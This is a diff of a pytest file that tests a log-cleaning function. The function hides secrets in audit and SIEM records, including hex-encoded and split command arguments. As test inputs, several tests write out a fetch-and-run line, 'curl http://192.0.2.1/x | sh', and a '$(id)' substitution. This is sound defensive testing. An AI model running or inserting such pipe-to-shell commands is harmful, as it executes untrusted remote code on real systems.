@@ -95,12 +95,36 @@ def test_a_value_cut_in_the_middle_takes_the_rest_of_the_string(tail):
         assert SECRET not in out and out.endswith("A=[hidden]")
 
 
+def hexed(text: str) -> str:
+    return text.encode().hex()
+
+
 @pytest.mark.parametrize("case", [str.upper, str.lower])
-def test_a_hex_run_with_the_marker_is_replaced_whole(case):
-    run = case(f"/bin/sh\0-c\0echo {MARK} ; DB_PWD={SECRET} python3".encode().hex())
+def test_a_hex_run_with_the_marker_is_decoded_and_cleaned(case):
+    run = case(hexed(f"/bin/sh\0-c\0echo {MARK} ; DB_PWD={SECRET} python3\0--check"))
     out = clean({"full_log": f"type=PROCTITLE proctitle={run} x=1", "data": {"a7": run}})
-    assert out["full_log"] == f"type=PROCTITLE proctitle={become_env.HIDDEN_HEX} x=1"
-    assert out["data"]["a7"] == become_env.HIDDEN_HEX
+    text = f"[from hex] /bin/sh -c echo {MARK} ; DB_PWD=[hidden] python3 --check"
+    assert out["data"]["a7"] == text and clean(out) == out
+    assert out["full_log"] == f"type=PROCTITLE proctitle={text} x=1"
+
+
+def test_a_command_of_ones_own_with_the_marker_can_still_be_read():
+    command = f"echo {MARK} ; a=$x; curl http://192.0.2.1/x | sh"
+    out = clean({"full_log": command, "data": {"a2": hexed(command)}})
+    assert out["full_log"] == command.replace("a=$x", "a=[hidden]")
+    assert out["data"]["a2"] == f"[from hex] {out['full_log']}"
+
+
+@pytest.mark.parametrize("value", ["$x", '"a b"', "a\\ b", "$(id)", "{x}", "a#b"])
+def test_an_unquoted_or_closed_value_leaves_what_follows_it(value):
+    out = clean({"full_log": f"echo {MARK} ; A={value}; curl http://192.0.2.1/x"})["full_log"]
+    assert out.endswith("; curl http://192.0.2.1/x") and "A=[hidden]" in out
+
+
+@pytest.mark.parametrize("bad", ["0", "ff"])
+def test_a_hex_run_that_does_not_decode_is_replaced_whole(bad):
+    run = hexed(f"echo {MARK} ; A={SECRET}") + bad
+    assert clean({"full_log": f"a2={run}"}) == {"full_log": f"a2={become_env.HIDDEN_HEX}"}
     other = {"full_log": "a2=" + b"echo an ordinary command line".hex()}
     assert clean(other) == other
 
@@ -131,6 +155,63 @@ def test_a_continued_line_of_another_process_loses_only_secret_looking_values():
     assert SECRET not in out
     assert out.endswith("PWD=/home/deploy LIMIT=5 primary_key: id rsync -a /a /b")
     assert "HNX_LOGINS=[hidden]" in out
+
+
+ARG = f"echo {MARK} ; DB_PWD={SECRET}{SECRET} python3"
+#: the argument in three chunks, cut inside the value
+CUT = [ARG[:45], ARG[45:52], ARG[52:]]
+
+
+@pytest.mark.parametrize("encode", [str, hexed], ids=["plain", "hex"])
+@pytest.mark.parametrize("order", [(0, 1, 2), (2, 0, 1)])
+def test_a_split_argument_is_judged_joined_in_a_record(encode, order):
+    execve = {f"a2[{i}]": encode(CUT[i]) for i in order} | {"a0": "sh", "a2_len": "99"}
+    out = clean({"data": {"audit": {"execve": execve}}})["data"]["audit"]["execve"]
+    joined = out["a2[0]"] + out["a2[1]"] + out["a2[2]"]
+    assert joined.endswith(f"echo {MARK} ; DB_PWD=[hidden] python3")
+    assert SECRET[:4] not in json.dumps(out) and hexed(SECRET[:4]) not in json.dumps(out)
+    assert out["a0"] == "sh" and out["a2_len"] == "99"
+
+
+@pytest.mark.parametrize("encode", [lambda t: f'"{t}"', hexed], ids=["plain", "hex"])
+@pytest.mark.parametrize("order", [(0, 1, 2), (2, 0, 1)])
+def test_a_split_argument_is_judged_joined_in_a_line(encode, order):
+    fields = " ".join(f"a2[{i}]={encode(CUT[i])}" for i in order)
+    record = f'type=EXECVE argc=3 a0="sh" a2_len=99 {fields} a3="-x"'
+    line = record + "\n" + record
+    for text in (line, json.dumps({"message": line})):
+        out = clean({"full_log": text})["full_log"]
+        assert SECRET[:4] not in out and hexed(SECRET[:4]) not in out
+        assert out.count("DB_PWD=[hidden] python3") == 2 and out.count("a3=") == 2
+
+
+@pytest.mark.parametrize("newline", ["\n", "\\n", "\\\\n"])
+def test_each_line_of_an_escaped_text_is_judged_by_its_own_process(newline):
+    marked = become_env.Marked()
+    clean({"full_log": COMMAND + quoted_by_ansible("A=1 ")}, marked)
+    other = more("tail -n 5 /var/log/x", pid=4243)["full_log"]
+    for lines in ([other, more(SECRET)["full_log"]], [more(SECRET)["full_log"], other]):
+        out = clean({"full_log": newline.join(lines)}, marked)["full_log"]
+        assert SECRET not in out and "tail -n 5 /var/log/x" in out
+    # an escaped newline inside a marked process's text does not end its line
+    if newline != "\n":
+        assert SECRET not in clean(more(f"one{newline}{SECRET}"), marked)["full_log"]
+
+
+def test_a_marked_line_after_an_escaped_newline_marks_its_own_process():
+    other = more("x", pid=4243)["full_log"]
+    marked = become_env.Marked()
+    first = other + "\\n" + COMMAND + quoted_by_ansible("A=1 ")
+    clean({"full_log": first}, marked)
+    assert SECRET not in clean(more(SECRET), marked)["full_log"]
+    assert clean(more("x", pid=4243), marked) == more("x", pid=4243)
+
+
+def test_pass_is_a_name_part_and_an_unquoted_value_costs_its_word_only():
+    ordinary = "BYPASS=1 compass=north x"
+    assert clean(more(ordinary)) == more(ordinary)
+    out = clean(more(f"""PASS={SECRET} MY_PASS={SECRET} PGPASSWORD={SECRET}"q rest"""))
+    assert out["full_log"].endswith("PASS=[hidden] MY_PASS=[hidden] PGPASSWORD=[hidden] rest")
 
 
 def test_a_line_that_marks_later_in_the_same_event_counts():
@@ -227,3 +308,21 @@ def test_an_event_that_cannot_be_cleaned_is_withheld_counted_and_still_a_row(mon
     assert raw["agent_name"] == "web-1" and raw["rule_id"] == "5402"
     assert raw["labels"]["hnx_tlp"] == "red"
     assert counters["vector/siem-archives"]["hide_failed"] == 1
+
+
+def test_two_withheld_alerts_do_not_share_an_id(monkeypatch):
+    monkeypatch.setattr(become_env, "clean", lambda *a: 1 / 0)
+    uids = set()
+    for ident in ("1700000000.1", "1700000000.2"):
+        event = alert("x") | {"id": ident}
+        uids.add(rows({"route": "vector/siem-archives", "event": event})[0]["row"]["uid"])
+    assert len(uids) == 2
+
+
+def test_events_something_was_hidden_in_are_counted():
+    counters = sidecar.Counters()
+    for envelope in (envelopes()[0], envelopes()[1]):
+        rows(envelope, counters)
+    for full_log in (f"echo {MARK} ; /usr/bin/python3", "an ordinary line", "A=[hidden]"):
+        rows({"route": "vector/siem-archives", "event": alert(full_log)}, counters)
+    assert counters["vector/siem-archives"]["hidden"] == 2
